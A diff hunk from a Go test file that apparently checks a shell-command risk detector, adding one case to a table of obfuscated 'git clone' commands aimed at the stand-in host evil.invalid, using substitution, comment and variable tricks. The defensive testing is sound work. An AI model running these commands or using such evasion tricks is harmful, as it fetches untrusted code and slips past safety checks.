@@ -376,6 +376,7 @@ func TestShellRiskGitClone(t *testing.T) {
 		{`U=evil.invalid/x?; git clone https://$U@github.com/x`, true},
 		{"git clone https://github.com`printf .evil.invalid`/x", true},
 		{"echo hi # it's \"\ngit clone http://evil.invalid/x", true},
+		{"echo $(true)#; git clone http://evil.invalid/x", true},
 		{"git clone git+ssh://git@github.com/x/y", false},
 		{"git clone git+ssh://evil.invalid/x", true},
 		{"git clone https://github.com./x/y", false},
